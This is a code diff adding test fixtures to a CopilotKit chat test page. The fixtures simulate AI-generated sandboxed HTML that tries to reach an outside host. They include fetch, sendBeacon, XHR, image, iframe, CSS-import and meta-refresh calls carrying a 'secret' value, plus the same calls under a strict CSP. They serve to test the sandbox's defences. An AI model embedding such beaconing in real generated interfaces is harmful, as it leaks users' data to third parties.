@@ -1,8 +1,13 @@
 // SPDX-License-Identifier: EUPL-1.2
 // Copyright (c) 2026 WeValue Consulting
 import {
+  type ActivityMessage,
   CopilotChatMessageView,
   CopilotKitProvider,
+  MCPAppsActivityType,
+  OpenGenerativeUIActivityType,
+  useCopilotKit,
+  useRenderActivityMessage,
 } from "@copilotkit/react-core/v2";
 import {
   createGenerativeUI,
@@ -10,7 +15,7 @@ import {
   standardUI,
   useGenerativeUIRuntime,
 } from "@copilotkit/react-core/v2/generative-ui";
-import { useEffect } from "react";
+import { useEffect, useState } from "react";
 import { createRoot } from "react-dom/client";
 import { Streamdown } from "streamdown";
 import {
@@ -18,6 +23,7 @@ import {
   TranscriptAttachments,
 } from "@/components/channels/chat-transcript";
 import { AttachmentStrip } from "@/components/channels/composer/attachment-strip";
+import { useLateRenderers } from "@/components/channels/late-renderers";
 import { BOT_MESSAGE_VIEW } from "@/components/channels/bot-chat-view";
 import { StepOutput } from "@/components/channels/tool-activity";
 import { GalleryMarkdown } from "@/components/gallery/markdown";
@@ -28,6 +34,7 @@ import {
   OPENBOT_UI,
 } from "@/lib/copilot/a2ui";
 import { A2UIMarkdown } from "@/lib/copilot/a2ui-markdown";
+import { generativeHtmlProviderOptions } from "@/lib/copilot/generative-ui";
 import { setLocale } from "@/lib/i18n";
 import {
   markdownComponents,
@@ -488,6 +495,163 @@ function Temoins() {
   );
 }
 
+/**
+ * #490 : une interface générée en HTML, telle que le runtime la fait de l'appel `generateSandboxedUi`
+ * du modèle (une activité `open-generative-ui`), finie. Le HTML, son CSS et ses scripts sont écrits
+ * par le modèle.
+ */
+function interfaceHtml(
+  id: string,
+  html: string,
+  ecrits: { css?: string; jsExpressions?: string[] } = {},
+): ActivityMessage {
+  return {
+    id: `html-${id}`,
+    role: "activity",
+    activityType: OpenGenerativeUIActivityType,
+    content: {
+      initialHeight: 60,
+      generating: false,
+      html: [html],
+      htmlComplete: true,
+      ...(ecrits.css ? { css: ecrits.css, cssComplete: true } : {}),
+      ...(ecrits.jsExpressions
+        ? { jsExpressions: ecrits.jsExpressions, jsExpressionsComplete: true }
+        : {}),
+    },
+  };
+}
+
+/**
+ * #490 : chaque façon dont un HTML fait charger une ressource, sous `${HOTE}/<dossier>/` : feuille de
+ * style, préchargement, prélecture, script d'un CDN, image, `srcset`, `<picture>`, cadre, affiche
+ * d'une vidéo, `<object>`, `<embed>`, image d'un SVG ; dans le CSS, `@import`, une police et un fond ;
+ * dans les scripts, `fetch`, `sendBeacon`, une image et `XMLHttpRequest`.
+ */
+function ressources(dossier: string) {
+  const a = (nom: string) => `${HOTE}/${dossier}/${nom}`;
+  return {
+    html: [
+      `<link rel="stylesheet" href="${a("feuille.css")}">`,
+      `<link rel="preload" as="image" href="${a("prechargee.png")}">`,
+      `<link rel="prefetch" href="${a("prelue.js")}">`,
+      `<script src="${a("cdn.js")}"></script>`,
+      `<img src="${a("image.png?d=secret")}" alt="">`,
+      `<img srcset="${a("srcset.png")} 1x" alt="">`,
+      `<picture><source srcset="${a("source.png")}"><img alt=""></picture>`,
+      `<div class="fond">fond</div><span class="police">police</span>`,
+      `<iframe src="${a("cadre.html")}"></iframe>`,
+      `<video poster="${a("affiche.png")}"></video>`,
+      `<object data="${a("objet.png")}" type="image/png"></object>`,
+      `<embed src="${a("embed.png")}" type="image/png">`,
+      `<svg width="4" height="4"><image href="${a("svg-image.png")}" width="4" height="4"/></svg>`,
+    ].join(""),
+    css: `@import url("${a("import.css")}"); @font-face { font-family: Distante; src: url("${a("police.woff2")}"); } .fond { background: url("${a("fond.png")}"); } .police { font-family: Distante; }`,
+    jsExpressions: [
+      `fetch("${a("fetch?d=secret")}").catch(function () {});`,
+      `navigator.sendBeacon("${a("balise")}", "secret");`,
+      `new Image().src = "${a("js-image.png")}";`,
+      `var xhr = new XMLHttpRequest(); xhr.open("GET", "${a("xhr")}"); xhr.send();`,
+    ],
+  };
+}
+
+/**
+ * #490 : une politique de sécurité du contenu stricte, posée en tête du HTML, avant le script du bac à
+ * sable du SDK. Elle arrête les ressources ; elle ne règle pas la navigation du cadre lui-même.
+ */
+const CSP_DANS_LE_CADRE = `<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data:; font-src data:; base-uri 'none'; form-action 'none'">`;
+
+/**
+ * #490 : les interfaces en HTML d'une conversation. Une avec chaque ressource ; deux qui font naviguer
+ * leur cadre, par `<meta http-equiv="refresh">` et par `location` ; puis les mêmes, sous la
+ * politique stricte (`/html-csp/`).
+ */
+const INTERFACES_HTML: ActivityMessage[] = [
+  interfaceHtml("ressources", ressources("html").html, ressources("html")),
+  interfaceHtml(
+    "rafraichi",
+    `<meta http-equiv="refresh" content="0;url=${HOTE}/html/rafraichi.html?d=secret"><p>rafraichi</p>`,
+  ),
+  interfaceHtml("navigation", "<p>navigation</p>", {
+    jsExpressions: [`location.href = "${HOTE}/html/navigation.html?d=secret";`],
+  }),
+  interfaceHtml(
+    "csp-ressources",
+    `${CSP_DANS_LE_CADRE}<head></head>${ressources("html-csp").html}`,
+    ressources("html-csp"),
+  ),
+  interfaceHtml(
+    "csp-rafraichi",
+    `${CSP_DANS_LE_CADRE}<head><meta http-equiv="refresh" content="0;url=${HOTE}/html-csp/rafraichi.html?d=secret"></head><p>rafraichi</p>`,
+  ),
+  interfaceHtml(
+    "csp-navigation",
+    `${CSP_DANS_LE_CADRE}<head></head><p>navigation</p>`,
+    {
+      jsExpressions: [
+        `location.href = "${HOTE}/html-csp/navigation.html?d=secret";`,
+      ],
+    },
+  ),
+];
+
+/**
+ * #490 : les interfaces en HTML dessinées comme le transcript dessine une activité
+ * (`TranscriptActivity` : `useRenderActivityMessage`, redessinée à l'arrivée des moteurs de rendu).
+ * La page dit si les moteurs du fournisseur sont en place (celui des applications MCP l'est toujours),
+ * si celui des interfaces en HTML en est, et si le runtime a répondu (`/api/copilotkit/info`, qui
+ * peut aussi l'ouvrir).
+ */
+function InterfacesHtml() {
+  const { copilotkit } = useCopilotKit();
+  useLateRenderers(copilotkit, true, undefined);
+  const [runtime, setRuntime] = useState(copilotkit.runtimeConnectionStatus);
+  useEffect(() => {
+    const abonnement = copilotkit.subscribe({
+      onRuntimeConnectionStatusChanged: () =>
+        setRuntime(copilotkit.runtimeConnectionStatus),
+    });
+    setRuntime(copilotkit.runtimeConnectionStatus);
+    return () => abonnement.unsubscribe();
+  }, [copilotkit]);
+  const { findRenderer, renderActivityMessage } = useRenderActivityMessage();
+  return (
+    <div
+      data-runtime={runtime}
+      data-moteurs={findRenderer(MCPAppsActivityType) ? "prets" : "attendus"}
+      data-moteur-html={
+        findRenderer(OpenGenerativeUIActivityType) ? "present" : "absent"
+      }
+    >
+      {INTERFACES_HTML.map((message) => (
+        <section key={message.id} id={message.id}>
+          {renderActivityMessage(message)}
+        </section>
+      ))}
+    </div>
+  );
+}
+
+/**
+ * #490 : le fournisseur du SDK avec ce que `CopilotProvider` lui passe quand les interfaces A2UI sont
+ * ouvertes, et l'interface en HTML ouverte (le piège) ou fermée (le réglage par défaut).
+ */
+function HtmlGenere({ ouvert }: { ouvert: boolean }) {
+  return (
+    <section id={ouvert ? "html-ouvert" : "html-ferme"}>
+      <CopilotKitProvider
+        runtimeUrl={`${location.origin}/api/copilotkit`}
+        enableInspector={false}
+        {...generativeUiProviderOptions(true)}
+        {...generativeHtmlProviderOptions(ouvert)}
+      >
+        <InterfacesHtml />
+      </CopilotKitProvider>
+    </section>
+  );
+}
+
 function Page() {
   // Le test attend cette marque : la page est montée, et ses effets ont tourné.
   useEffect(() => {
@@ -497,6 +661,8 @@ function Page() {
   if (vue === "defaut") return <Defaut />;
   if (vue === "a2ui-sdk") return <A2UIDuSdk />;
   if (vue === "temoins") return <Temoins />;
+  if (vue === "html-ouvert") return <HtmlGenere ouvert />;
+  if (vue === "html-ferme") return <HtmlGenere ouvert={false} />;
   return <Surfaces />;
 }
 
